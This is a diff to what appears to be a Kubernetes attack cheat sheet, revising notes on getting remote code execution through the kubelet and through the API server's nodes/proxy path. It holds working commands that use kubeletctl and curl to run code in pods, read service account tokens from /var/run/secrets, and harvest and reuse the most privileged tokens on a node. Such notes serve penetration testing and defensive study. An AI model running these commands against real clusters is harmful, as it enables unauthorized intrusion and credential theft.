@@ -97,13 +97,18 @@ kubeletctl -i --server <node> scan rce
 # Exec in a pod via the kubelet (bypasses API-server RBAC + some audit)
 kubeletctl -i --server <node> exec \
   "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p <pod> -c <container> -n <ns>
-# Raw kubelet exec
+# Raw kubelet exec. /run is a POST endpoint (cmd in the POST body) that returns command output:
 curl -sk -H "Authorization: Bearer $TOKEN" -XPOST \
   "https://<node>:10250/run/<ns>/<pod>/<container>" -d "cmd=id"
 
-# nodes/proxy GET -> RCE (Horizon3): token needs only `nodes/proxy get` + kubelet reachability
-curl -sk -H "Authorization: Bearer $TOKEN" \
-  "$APISERVER/api/v1/nodes/<node>/proxy/run/<ns>/<pod>/<container>?cmd=id"
+# nodes/proxy -> RCE (Horizon3 "When Read-Only Isn't"): the `nodes/proxy` *get* verb alone reaches the
+# kubelet /exec endpoint, which is driven over a WebSocket upgraded from a GET — hence a read-only
+# (get) token gets RCE. /run instead needs POST, which through the proxy requires `nodes/proxy create`,
+# so a get-only token cannot use /run. kubeletctl handles the /exec WebSocket for you:
+kubeletctl -i --server <node> --kubelet-api-server "$APISERVER" exec "id" -p <pod> -c <container> -n <ns>
+# POST /run via the proxy (needs `nodes/proxy create`, not just get):
+curl -sk -H "Authorization: Bearer $TOKEN" -XPOST \
+  "$APISERVER/api/v1/nodes/<node>/proxy/run/<ns>/<pod>/<container>" -d "cmd=id"
 # -> harvest the SA token of every pod on the node, reuse the most privileged
 ```
 
